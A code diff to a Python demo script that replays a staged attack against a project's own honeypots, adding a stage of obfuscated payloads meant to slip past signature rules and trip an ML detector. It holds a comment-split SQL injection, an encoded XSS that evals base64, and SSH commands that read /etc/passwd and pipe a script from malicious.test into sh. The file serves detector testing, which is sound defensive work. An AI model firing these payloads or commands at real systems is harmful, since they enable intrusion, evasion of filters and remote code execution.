@@ -1,4 +1,4 @@
-"""Demo traffic generator that replays a four-stage attack against the running HoneyGuard honeypots."""
+"""Demo traffic generator that replays a five-stage attack against the running HoneyGuard honeypots."""
 
 import argparse
 import logging
@@ -18,7 +18,7 @@ HTTP_TIMEOUT = 5
 SSH_CONNECT_TIMEOUT = 5
 SSH_PROMPT_TIMEOUT = 5
 SHELL_PROMPT_SUFFIX = "# "
-TOTAL_STAGES = 4
+TOTAL_STAGES = 5
 
 BROWSER_UA = "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36"
 GOBUSTER_UA = "gobuster/3.6"
@@ -57,6 +57,16 @@ SSH_COMMANDS = [
     "cat /etc/passwd",
     "wget http://malicious.test/dropper.sh",
     "curl http://malicious.test/payload.sh | sh",
+]
+
+# Obfuscated payloads that evade the signature rules and are caught by the ML detector instead.
+EVASION_WEB_PAYLOADS = [
+    ("Inline-comment SQLi", "GET", "/search", {"q": "1 UN/**/ION SE/**/LECT password FROM users"}, BROWSER_UA),
+    ("Double-encoded XSS", "GET", "/view",
+     {"doc": "%3Cimg%20src%3Dx%20onpointerdown%3Deval(atob('ZmV0Y2goMSk='))%3E"}, BROWSER_UA),
+]
+EVASION_SSH_COMMANDS = [
+    "python3 -c 'import os;os.system(\"id\")'",
 ]
 
 
@@ -149,12 +159,16 @@ def stage_brute_force(http):
         step(f"POST /login  {credential:<28} -> HTTP {status}")
 
 
-def stage_web_exploitation(http):
-    stage_header(3, "HTTP Web Exploitation")
-    for label, method, path, params, user_agent in WEB_EXPLOITS:
+def send_web_payloads(http, payloads):
+    for label, method, path, params, user_agent in payloads:
         status = http.send(method, path, params, user_agent)
         payload = " ".join(f"{key}={value}" for key, value in params.items())
         step(f"{label:<18} {method:<4} {path:<10} {payload[:46]:<46} -> HTTP {status}")
+
+
+def stage_web_exploitation(http):
+    stage_header(3, "HTTP Web Exploitation")
+    send_web_payloads(http, WEB_EXPLOITS)
 
 
 def read_until_prompt(channel, timeout=SSH_PROMPT_TIMEOUT):
@@ -183,6 +197,16 @@ def first_output_line(raw, command):
 
 def stage_ssh(host, port, delay, stats):
     stage_header(4, "SSH Login & Post-Exploitation Commands")
+    run_ssh_session(host, port, delay, stats, SSH_COMMANDS)
+
+
+def stage_evasion(http, host, port, delay, stats):
+    stage_header(5, "Obfuscated / Evasion Payloads (ML Anomaly)")
+    send_web_payloads(http, EVASION_WEB_PAYLOADS)
+    run_ssh_session(host, port, delay, stats, EVASION_SSH_COMMANDS)
+
+
+def run_ssh_session(host, port, delay, stats, commands):
     username, password = SSH_CREDENTIALS
 
     client = paramiko.SSHClient()
@@ -202,7 +226,7 @@ def stage_ssh(host, port, delay, stats):
     try:
         channel = client.invoke_shell(term="xterm", width=200, height=50)
         read_until_prompt(channel)
-        for command in SSH_COMMANDS:
+        for command in commands:
             channel.send(command + "\n")
             output = read_until_prompt(channel)
             stats.ssh_commands += 1
@@ -293,6 +317,7 @@ def main():
         stage_brute_force(http)
         stage_web_exploitation(http)
         stage_ssh(args.ssh_host, args.ssh_port, args.delay, stats)
+        stage_evasion(http, args.ssh_host, args.ssh_port, args.delay, stats)
     except ServiceUnavailable as exc:
         print(f"\n[!] Lost connection to a honeypot service: {exc}", file=sys.stderr)
         print("[!] Make sure 'python main.py' is still running, then retry.", file=sys.stderr)
